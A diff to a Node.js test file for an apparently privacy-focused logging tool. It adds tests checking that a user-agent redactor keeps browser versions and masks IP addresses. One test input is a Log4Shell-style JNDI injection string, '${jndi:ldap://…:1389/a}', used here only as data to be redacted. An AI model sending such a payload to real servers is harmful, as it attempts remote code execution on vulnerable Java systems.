@@ -1,7 +1,7 @@
 import { test } from "node:test";
 import assert from "node:assert/strict";
 import rules from "../rules/rules.json" with { type: "json" };
-import { redactText, sanitizeHeaders } from "../src/redact.js";
+import { redactText, redactUserAgent, sanitizeHeaders } from "../src/redact.js";
 import { makeFormMatchers, summarizeForm, sanitizeQuery, parseBody } from "../src/forms.js";
 import { ipPrefix, hashIp, compileRanges, inRanges, parseIPv6, monthKey } from "../src/privacy.js";
 
@@ -139,4 +139,14 @@ test("IP hashes are stable within a salt and change with the salt", async () => 
   assert.notEqual(a, await hashIp("203.0.113.6", "salt-a"));
   assert.match(a, /^[0-9a-f]{20}$/);
   assert.equal(monthKey(Date.UTC(2026, 0, 31, 23)), "2026-01");
+});
+
+test("browser versions in user agents are kept, real addresses are not", () => {
+  const chrome = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36";
+  assert.equal(redactUserAgent(chrome), chrome);
+  assert.equal(redactUserAgent("scanner (from 203.0.113.9) Chrome/120.0.0.0"), "scanner (from [ip]) Chrome/120.0.0.0");
+  assert.equal(redactUserAgent("${jndi:ldap://203.0.113.9:1389/a}"), "${jndi:ldap://[ip]:1389/a}");
+  assert.equal(redactUserAgent(null), "");
+  const h = sanitizeHeaders([["user-agent", chrome]]);
+  assert.equal(h["user-agent"], chrome);
 });
